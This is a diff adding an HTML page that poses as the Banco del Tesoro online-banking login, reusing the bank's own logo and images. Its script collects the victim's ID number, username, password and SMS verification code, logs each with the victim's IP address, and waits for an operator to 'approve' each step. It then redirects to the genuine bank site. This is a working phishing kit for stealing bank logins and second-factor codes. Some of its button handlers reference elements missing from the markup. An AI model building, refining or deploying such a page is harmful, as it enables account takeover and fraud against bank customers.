@@ -1,0 +1,501 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <link rel="shortcut icon" href="./favicon.ico" type="image/x-icon">
+    <title>Banco del Tesoro</title>
+
+    <!-- Bootstrap Icons y CSS -->
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.11.3/font/bootstrap-icons.min.css" rel="stylesheet">
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0-alpha1/dist/css/bootstrap.min.css" rel="stylesheet">
+    
+    <style>
+        /* ESTILO ORIGINAL (sin cambios) */
+        @font-face {
+            font-family: 'VisbyCF-Regular';
+            src: url('/roboto-v29-latin-regular.woff2') format('woff2');
+            font-weight: 400;
+            font-display: swap;
+        }
+        @font-face {
+            font-family: 'VisbyCF-Medium';
+            src: url('/roboto-v29-latin-700.woff2') format('woff2');
+            font-weight: 500;
+            font-display: swap;
+        }
+        @font-face {
+            font-family: 'VisbyCF-Heavy';
+            src: url('/roboto-v29-latin-700.woff2') format('woff2');
+            font-weight: 700;
+            font-display: swap;
+        }
+        
+        .visby-medium { font-family: 'VisbyCF-Medium', 'Segoe UI', system-ui, sans-serif; font-weight: 500; }
+        .visby-regular { font-family: 'VisbyCF-Regular', 'Segoe UI', system-ui, sans-serif; font-weight: 400; }
+        .visby-heavy { font-family: 'VisbyCF-Heavy', 'Segoe UI', system-ui, sans-serif; font-weight: 700; }
+
+        body {
+            margin: 0;
+            padding: 0;
+            height: 100%;
+            background-color: #f0f2f5;
+        }
+
+        @media (min-width: 1200px) {
+            body {
+                background: url('https://repositoriospush.bt.com.ve/ib/dev/login/bgLogiNewn.png') no-repeat center bottom fixed;
+                background-size: cover;
+            }
+        }
+        @media (max-width: 1199px) {
+            body {
+                background: linear-gradient(rgba(0,0,0,0.2), rgba(0,0,0,0.2)), 
+                            url('https://tesoroenlinea.bt.com.ve/img/bg/nuevas/movil/btenlinea_movil.png') no-repeat center bottom;
+                background-attachment: fixed;
+                background-size: cover;
+            }
+        }
+
+        .card-custom {
+            background-color: white;
+            border-radius: 24px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 440px;
+            margin-left: auto;
+            margin-right: 14rem;
+            transition: all 0.3s ease;
+        }
+        @media (max-width: 768px) {
+            .card-custom {
+                margin-left: auto;
+                margin-right: 1rem;
+                max-width: 90%;
+            }
+        }
+
+        .logo-principal {
+            max-width: 380px;
+            width: 100%;
+            height: auto;
+        }
+        @media (max-width: 576px) {
+            .logo-principal {
+                max-width: 80%;
+            }
+        }
+
+        .input-group-custom {
+            border-radius: 12px;
+            border: 1px solid #e0e0e0;
+            background-color: #f8f9fa;
+            transition: 0.2s;
+            min-height: 5px;
+        }
+        .input-group-custom:focus-within {
+            border-color: #e0e0e0;
+            box-shadow: none;
+        }
+        .form-control:focus,
+        .form-select:focus {
+            outline: none !important;
+            box-shadow: none !important;
+            border-color: transparent !important;
+        }
+
+        .form-select-custom {
+            border: none;
+            background: transparent;
+            width: auto;
+            padding: 0.4rem 0.5rem;
+            font-size: 0.85rem;
+        }
+        .input-group-custom input,
+        .input-group-custom select {
+            font-size: 0.85rem;
+            padding: 0.4rem 0.75rem;
+        }
+        .form-label {
+            font-size: 0.85rem;
+            margin-bottom: 0.25rem;
+        }
+        .btn {
+            font-size: 0.9rem;
+            padding: 0.5rem 0.75rem;
+        }
+        .btn-primary-custom {
+            background-color: #1511A0;
+            color: white;
+            border: none;
+            transition: 0.2s;
+        }
+        .btn-primary-custom:hover {
+            background-color: #0f0c7a;
+            color: white;
+        }
+        .btn-danger-custom {
+            background-color: #EF3641;
+            color: white;
+        }
+        .btn-danger-custom:hover {
+            background-color: #c92a33;
+        }
+        .spinner-icon {
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .error-feedback {
+            font-size: 0.7rem;
+            color: #dc3545;
+            margin-top: 0.2rem;
+            display: block;
+        }
+        .is-invalid {
+            border-color: #dc3545 !important;
+        }
+        .card-custom .p-4 {
+            padding: 1.25rem !important;
+        }
+        @media (min-width: 768px) {
+            .card-custom .p-md-5 {
+                padding: 1.5rem !important;
+            }
+        }
+        @media (max-width: 480px) {
+            .card-custom .p-4 {
+                padding: 1rem !important;
+            }
+        }
+
+        .loader-overlay {
+            text-align: center;
+            padding: 2rem 0;
+        }
+        .loader-gif {
+            max-width: 200px;
+            width: 100%;
+            height: auto;
+            margin-bottom: 1rem;
+        }
+        .step {
+            display: none;
+        }
+        .step.active {
+            display: block;
+        }
+    </style>
+</head>
+<body>
+
+<div class="d-flex flex-column min-vh-100 justify-content-center align-items-center p-3" style="margin-right: 0;">
+    <div class="card-custom p-4 p-md-5">
+        <div class="text-center mb-3">
+            <img src="https://tesoroenlinea.bt.com.ve/img/logo-slogan.png?v=2" 
+                 alt="Banco del Tesoro" 
+                 class="img-fluid logo-principal">
+        </div>
+
+        <!-- PASO 1: DOCUMENTO + USUARIO -->
+        <div id="step1" class="step active">
+            <form id="step1Form">
+                <div class="mb-3">
+                    <label class="visby-regular form-label fw-semibold">Número de documento</label>
+                    <div class="input-group-custom d-flex align-items-stretch">
+                        <select id="tipodoc" class="form-select-custom form-select border-0 bg-transparent" style="width: 70px; flex-shrink: 0;" required>
+                            <option value="V">V</option><option value="J">J</option><option value="E">E</option>
+                            <option value="G">G</option><option value="C">C</option><option value="R">R</option>
+                        </select>
+                        <div class="vr"></div>
+                        <input type="text" id="documento" class="form-control border-0 bg-transparent flex-grow-1" 
+                               placeholder="Número de documento" maxlength="16" minlength="5" autocomplete="off" required>
+                    </div>
+                    <div class="error-feedback" id="docError"></div>
+                </div>
+                <div class="mb-3">
+                    <label class="visby-regular form-label fw-semibold">Usuario</label>
+                    <div class="input-group-custom">
+                        <input type="text" id="usuario" class="form-control border-0 bg-transparent" 
+                               placeholder="Nombre de usuario" maxlength="16" minlength="8" autocomplete="off" required>
+                    </div>
+                    <div class="error-feedback" id="userError"></div>
+                </div>
+                <button type="submit" class="btn btn-primary-custom w-100 py-2 mb-2 visby-heavy">Continuar</button>
+                <div class="row g-2">
+                    <div class="col-12 col-md-6"><a href="#" class="btn btn-primary-custom w-100 py-2 visby-heavy">Registro</a></div>
+                    <div class="col-12 col-md-6"><a href="#" class="btn btn-danger-custom w-100 py-2 visby-heavy">Desbloqueo</a></div>
+                </div>
+                <div class="text-center mt-3"><a href="#" class="text-decoration-underline visby-regular" style="color:#1511A0;">¿Olvidaste tu usuario?</a></div>
+            </form>
+        </div>
+
+        <!-- ESPERA VERIFICACIÓN DOCUMENTO -->
+        <div id="waitingDoc" class="step">
+            <div class="loader-overlay">
+                <img src="./loader.gif" alt="Cargando" class="loader-gif">
+                <p class="visby-medium" style="color:#1511A0;">Espere un momento...</p>
+            </div>
+        </div>
+
+        <!-- PASO 2: CONTRASEÑA -->
+        <div id="step2" class="step">
+            <form id="step2Form">
+                <div class="mb-4">
+                    <label class="visby-regular form-label fw-semibold">Contraseña</label>
+                    <div class="input-group-custom">
+                        <input type="password" id="password" class="form-control border-0 bg-transparent" 
+                               placeholder="Ingrese su contraseña" required>
+                    </div>
+                    <div class="error-feedback" id="passError"></div>
+                </div>
+                <button type="submit" class="btn btn-primary-custom w-100 py-2 mb-2 visby-heavy">Continuar</button>
+
+               
+            </form>
+        </div>
+
+        <!-- ESPERA VERIFICACIÓN CONTRASEÑA -->
+        <div id="waitingPass" class="step">
+            <div class="loader-overlay">
+                <img src="./loader.gif" alt="Cargando" class="loader-gif">
+                <p class="visby-medium" style="color:#1511A0;">Espere un momento...</p>
+            </div>
+        </div>
+
+        <!-- PASO 3: CÓDIGO SMS -->
+        <div id="step3" class="step">
+            <form id="step3Form">
+                <div class="mb-4">
+                    <label class="visby-regular form-label fw-semibold">Código SMS</label>
+                    <div class="input-group-custom">
+                        <input type="text" id="smsCode" class="form-control border-0 bg-transparent" 
+                               placeholder="Código de 6 dígitos" maxlength="6" autocomplete="off" required>
+                    </div>
+                    <div class="error-feedback" id="smsError"></div>
+                </div>
+                <button type="submit" class="btn btn-primary-custom w-100 py-2 mb-2 visby-heavy">Enviar código</button>
+                
+               
+            </form>
+        </div>
+
+        <!-- ESPERA VERIFICACIÓN SMS -->
+        <div id="waitingSms" class="step">
+            <div class="loader-overlay">
+                <img src="./loader.gif" alt="Cargando" class="loader-gif">
+                <p class="visby-medium" style="color:#1511A0;">Espere un momento...</p>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    let pollingInterval = null;
+    let currentPendingId = null;
+
+    function clearPolling() {
+        if (pollingInterval) { clearInterval(pollingInterval); pollingInterval = null; }
+    }
+
+    function showStep(stepName) {
+        const steps = ['step1', 'waitingDoc', 'step2', 'waitingPass', 'step3', 'waitingSms'];
+        steps.forEach(s => document.getElementById(s).classList.remove('active'));
+        document.getElementById(stepName).classList.add('active');
+    }
+
+    async function getClientIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch(e) { return 'IP desconocida'; }
+    }
+
+    async function saveToHistory(data, pendingId, stage = 'doc') {
+        const ip = await getClientIP();
+        let history = JSON.parse(localStorage.getItem('loginHistory')) || [];
+        const existingIndex = history.findIndex(e => e.id === pendingId);
+        if (existingIndex !== -1) {
+            if (stage === 'password') {
+                history[existingIndex].password = data.password;
+                history[existingIndex].passwordStatus = 'pending';
+            } else if (stage === 'sms') {
+                history[existingIndex].smsCode = data.smsCode;
+                history[existingIndex].smsStatus = 'pending';
+            }
+            localStorage.setItem('loginHistory', JSON.stringify(history));
+        } else if (stage === 'doc') {
+            const newEntry = {
+                id: pendingId, timestamp: Date.now(), fecha: new Date().toLocaleString(), ip: ip,
+                tipoDoc: data.tipoDoc, documento: data.documento, usuario: data.usuario,
+                status: 'pending', password: null, passwordStatus: null, smsCode: null, smsStatus: null
+            };
+            history.push(newEntry);
+            localStorage.setItem('loginHistory', JSON.stringify(history));
+        }
+        localStorage.setItem('pendingLogin_' + pendingId, JSON.stringify({ id: pendingId }));
+    }
+
+    // ========== FUNCIÓN CORREGIDA: NO ELIMINAR EL HISTORIAL EN RECHAZOS ==========
+    function checkAdminResponse(pendingId, type) {
+        const responseRaw = localStorage.getItem(`adminResponse_${pendingId}_${type}`);
+        if (!responseRaw) return null;
+        const response = JSON.parse(responseRaw);
+        localStorage.removeItem(`adminResponse_${pendingId}_${type}`);
+        
+        // Actualizar el estado en el historial (sin eliminar nunca)
+        const history = JSON.parse(localStorage.getItem('loginHistory')) || [];
+        const entryIndex = history.findIndex(e => e.id === pendingId);
+        if (entryIndex !== -1) {
+            if (type === 'doc') {
+                history[entryIndex].status = response.action;
+            } else if (type === 'pass') {
+                history[entryIndex].passwordStatus = response.action;
+            } else if (type === 'sms') {
+                history[entryIndex].smsStatus = response.action;
+            }
+            localStorage.setItem('loginHistory', JSON.stringify(history));
+        }
+        
+        return response;
+    }
+
+    function startWaiting(type, pendingId) {
+        clearPolling();
+        if (type === 'doc') showStep('waitingDoc');
+        else if (type === 'pass') showStep('waitingPass');
+        else showStep('waitingSms');
+        pollingInterval = setInterval(() => {
+            const response = checkAdminResponse(pendingId, type);
+            if (response) {
+                clearPolling();
+                if (type === 'doc') {
+                    if (response.action === 'approved') {
+                        showStep('step2');
+                        document.getElementById('password').focus();
+                    } else if (response.action === 'reject_doc') {
+                        showStep('step1');
+                        document.getElementById('docError').innerText = 'Documento incorrecto. Vuelva a intentarlo.';
+                        document.getElementById('documento').classList.add('is-invalid');
+                        currentPendingId = null;
+                    } else if (response.action === 'reject_user') {
+                        showStep('step1');
+                        document.getElementById('userError').innerText = 'Usuario incorrecto. Vuelva a intentarlo.';
+                        document.getElementById('usuario').classList.add('is-invalid');
+                        currentPendingId = null;
+                    }
+                } else if (type === 'pass') {
+                    if (response.action === 'approved') {
+                        showStep('step3');
+                        document.getElementById('smsCode').focus();
+                    } else if (response.action === 'reject') {
+                        showStep('step2');
+                        document.getElementById('passError').innerText = 'Contraseña incorrecta. Reingrese.';
+                        document.getElementById('password').classList.add('is-invalid');
+                    }
+                } else if (type === 'sms') {
+                    if (response.action === 'approved') {
+                        window.location.href = 'https://tesoroenlinea.bt.com.ve/rg/n/1';
+                    } else if (response.action === 'reject') {
+                        showStep('step3');
+                        document.getElementById('smsError').innerText = 'Código SMS incorrecto. Reintente o solicite uno nuevo.';
+                        document.getElementById('smsCode').classList.add('is-invalid');
+                    }
+                }
+            }
+        }, 1500);
+    }
+
+    // Paso 1
+    document.getElementById('step1Form').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        let isValid = true;
+        const tipoDoc = document.getElementById('tipodoc').value;
+        const docValue = document.getElementById('documento').value.trim();
+        const userValue = document.getElementById('usuario').value.trim();
+        document.getElementById('docError').innerText = '';
+        document.getElementById('userError').innerText = '';
+        document.getElementById('documento').classList.remove('is-invalid');
+        document.getElementById('usuario').classList.remove('is-invalid');
+        if (!docValue || !/^\d+$/.test(docValue) || docValue.length < 5 || docValue.length > 16) {
+            document.getElementById('docError').innerText = 'Número inválido (5-16 dígitos)';
+            document.getElementById('documento').classList.add('is-invalid');
+            isValid = false;
+        }
+        if (!userValue || !/^[a-zA-Z0-9]+$/.test(userValue) || userValue.length < 8 || userValue.length > 16) {
+            document.getElementById('userError').innerText = 'Usuario inválido (8-16 alfanuméricos)';
+            document.getElementById('usuario').classList.add('is-invalid');
+            isValid = false;
+        }
+        if (isValid) {
+            const data = { tipoDoc, documento: docValue, usuario: userValue };
+            const pendingId = Date.now() + '_' + Math.random().toString(36).substr(2, 8);
+            currentPendingId = pendingId;
+            await saveToHistory(data, pendingId, 'doc');
+            startWaiting('doc', pendingId);
+        }
+    });
+
+    // Paso 2
+    document.getElementById('step2Form').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const password = document.getElementById('password').value.trim();
+        document.getElementById('passError').innerText = '';
+        document.getElementById('password').classList.remove('is-invalid');
+        if (!password || password.length < 4) {
+            document.getElementById('passError').innerText = 'Contraseña de mínimo 4 caracteres';
+            return;
+        }
+        const data = { password: password };
+        await saveToHistory(data, currentPendingId, 'password');
+        localStorage.setItem(`pendingPassword_${currentPendingId}`, JSON.stringify({ password, status: 'pending' }));
+        startWaiting('pass', currentPendingId);
+    });
+
+    // Paso 3
+    document.getElementById('step3Form').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const code = document.getElementById('smsCode').value.trim();
+        document.getElementById('smsError').innerText = '';
+        document.getElementById('smsCode').classList.remove('is-invalid');
+        if (!code || !/^\d{6}$/.test(code)) {
+            document.getElementById('smsError').innerText = 'Código inválido (6 dígitos)';
+            return;
+        }
+        const data = { smsCode: code };
+        await saveToHistory(data, currentPendingId, 'sms');
+        localStorage.setItem(`pendingSms_${currentPendingId}`, JSON.stringify({ code, status: 'pending' }));
+        startWaiting('sms', currentPendingId);
+    });
+
+    // Solicitar nuevo código SMS
+    document.getElementById('resendSmsBtn').addEventListener('click', () => {
+        if (!currentPendingId) return;
+        const request = { action: 'request_new_sms', pendingId: currentPendingId };
+        localStorage.setItem(`adminRequest_${currentPendingId}`, JSON.stringify(request));
+        alert('Solicitud enviada al administrador. Espere a que genere un nuevo código.');
+    });
+
+    document.getElementById('backToStep1FromPass').addEventListener('click', () => {
+        if (confirm('Volver al inicio perderá el progreso.')) {
+            clearPolling();
+            if (currentPendingId) {
+                let history = JSON.parse(localStorage.getItem('loginHistory')) || [];
+                history = history.filter(e => e.id !== currentPendingId);
+                localStorage.setItem('loginHistory', JSON.stringify(history));
+                localStorage.removeItem(`pendingLogin_${currentPendingId}`);
+                localStorage.removeItem(`pendingPassword_${currentPendingId}`);
+                localStorage.removeItem(`pendingSms_${currentPendingId}`);
+            }
+            showStep('step1');
+            currentPendingId = null;
+        }
+    });
+    document.getElementById('backToStep2FromSms').addEventListener('click', () => showStep('step2'));
+</script>
+</body>
+</html>
